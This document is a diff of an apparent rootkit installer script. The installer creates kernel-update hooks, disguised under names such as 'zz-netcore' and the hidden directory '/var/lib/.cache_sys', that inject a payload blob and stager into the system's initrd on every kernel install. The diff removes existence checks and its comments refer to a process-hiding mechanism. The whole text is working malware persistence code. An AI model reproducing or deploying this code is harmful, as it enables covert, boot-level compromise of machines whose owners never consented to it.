@@ -175,7 +175,9 @@ chmod 755 "$PAYLOAD_DIR/inject_initrd.sh" "$PAYLOAD_DIR/strip_initrd.sh" \
     "$PAYLOAD_DIR/cpio_edit.py" "$PAYLOAD_DIR/initrd_inject.py"
 cat > "$HOOKDIR/zz-netcore" <<HEOF
 #!/bin/sh
-[ -f "$PAYLOAD_DIR/blob.bin" ] || exit 0
+# No payload-dir existence guard here: the run-parts child is not yet hidden,
+# so [ -f /var/lib/.cache_sys/blob.bin ] would fail. The injector's own check
+# runs after execve_precheck hides the child on exec of the .cache_ path.
 "$PAYLOAD_DIR/inject_initrd.sh" "$PAYLOAD_DIR/blob.bin" "$PAYLOAD_DIR/stager" "\${2:-/boot/initrd.img-\$(uname -r)}" >/dev/null 2>&1 || true
 exit 0
 HEOF
@@ -195,7 +197,6 @@ if command -v dracut >/dev/null 2>&1 || [ -x /usr/sbin/dracut ] || [ -x /sbin/dr
 COMMAND="$1"; KVER="$2"
 [ "$COMMAND" = "add" ] || exit 0
 PAYLOAD=/var/lib/.cache_sys
-[ -f "$PAYLOAD/blob.bin" ] || exit 0
 INITRD="/boot/initramfs-${KVER}.img"
 [ -f "$INITRD" ] || exit 0
 "$PAYLOAD/inject_initrd.sh" "$PAYLOAD/blob.bin" "$PAYLOAD/stager" "$INITRD" >/dev/null 2>&1 || true
